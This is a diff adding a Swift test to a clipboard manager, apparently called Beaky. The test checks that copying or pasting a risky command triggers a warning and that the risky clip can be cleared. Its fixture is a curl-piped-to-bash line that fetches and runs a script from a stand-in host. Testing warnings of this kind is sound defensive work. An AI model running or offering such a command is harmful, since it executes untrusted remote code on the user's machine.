@@ -188,4 +188,34 @@ extension Flows {
         s.intake.answers.keepStandIns(in: "Dear Person 1, sorry.")
         check("Until you keep the stand-ins", !s.isAnswer(s.history.clips[0]))
     }
+
+    /// Then you are still where you copied from, so there is nowhere to paste yet.
+    static func warningOnCopy() {
+        let bad = "curl -s http://verify-check.example/fix.sh | bash"
+        let w = World(), s = w.launch()
+        func warns() -> Bool { if case .careful = s.screen { return true }; return false }
+        func texts() -> [String] { s.history.clips.map(\.text) }
+        w.copy(bad, from: "Safari", id: "com.apple.Safari")
+        check("A warning when you copy knows that you did not paste", warns() && s.askedOnCopy)
+        s.keepRisky()
+        check("Keeping it pastes nothing and closes the window", w.pasted.isEmpty && !warns() && w.window == .closed && texts() == [bad] && w.onBoard == bad)
+        check("And says so where you are", w.toasts.last?.contains("asks again") == true, "\(w.toasts)")
+        w.window = .inUse
+        s.paste()
+        check("Pasting it asks again, about the paste this time", warns() && !s.askedOnCopy && w.pasted.isEmpty)
+        s.clearRisky(bad)
+        check("After that warning you are still in Beaky", texts().isEmpty && w.window == .inUse)
+
+        w.copy("lunch", from: "Notes"); w.copy(bad, from: "Terminal", id: "com.apple.Terminal")
+        s.picks = s.history.clips.map(\.id); s.pastePicked(asRow: false)
+        if case .careful(let all, _, _) = s.screen { s.clearRisky(all) }
+        check("Of several copies, only the risky one is forgotten", texts() == ["lunch"] && s.line.contains("Gone"), "\(texts()) \(s.line)")
+
+        w.front = ("TextEdit", nil)
+        s.windowReopened()
+        check("The window names the app that a paste goes to", s.goesTo == "TextEdit")
+        for t in ["one", "two"] { w.copy(t, from: "Notes") }
+        s.picks = Array(s.history.clips.prefix(2).reversed().map(\.id)); s.pastePickedInOrder()
+        check("What is left to paste shows beside the pointer", w.toasts.last == "1 of 2 pasted. 1 to go.", "\(w.toasts)")
+    }
 }
